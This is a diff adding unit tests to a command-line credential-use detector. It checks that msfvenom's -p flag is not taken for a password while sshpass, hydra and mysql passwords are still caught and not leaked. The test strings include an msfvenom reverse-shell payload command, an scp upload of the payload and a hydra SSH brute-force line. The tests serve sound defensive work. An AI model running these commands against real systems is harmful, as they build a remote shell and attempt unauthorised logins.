@@ -54,6 +54,34 @@ describe('credential use from a command line', () => {
   it('does not fire when a flag is followed by another flag', () => {
     expect(detectCredentialUse(`tool ${flag('password')} ${flag('verbose')}`)).toEqual([])
   })
+
+  // msfvenom's `-p` names the payload. Found by Spec 077 T030: every
+  // `msfvenom -p <payload>` in the labelled sample wrote a password_flag row.
+  const MSFVENOM = 'msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.7 LPORT=4444 -f exe -o rev.exe'
+
+  it('does not read msfvenom -p <payload> as a password', () => {
+    expect(detectCredentialUse(MSFVENOM)).toEqual([])
+    expect(detectCredentialUse(`sudo ${MSFVENOM}`)).toEqual([])
+  })
+
+  it('still reads -p as a password in another command on the same line as msfvenom', () => {
+    const line = `${MSFVENOM} && sshpass ${'-' + 'p'} ${PW} scp rev.exe admin@10.10.11.24:/tmp/`
+    const found = detectCredentialUse(line, { sources: ['password_flag'] })
+    expect(found).toHaveLength(1)
+    expect(JSON.stringify(found)).not.toContain(PW)
+  })
+
+  it('still reads -p as a password for the tools where it is one', () => {
+    for (const command of [
+      `hydra -l admin ${'-' + 'p'} ${PW} ssh://10.10.11.24`,
+      `sshpass ${'-' + 'p'} ${PW} ssh admin@10.10.11.24`,
+      `mysql -uroot ${'-' + 'p' + PW} -h db`
+    ]) {
+      const found = detectCredentialUse(command, { sources: ['password_flag'] })
+      expect(found, command.replace(PW, '<pw>')).toHaveLength(1)
+      expect(JSON.stringify(found)).not.toContain(PW)
+    }
+  })
 })
 
 describe('credential use from a URL', () => {
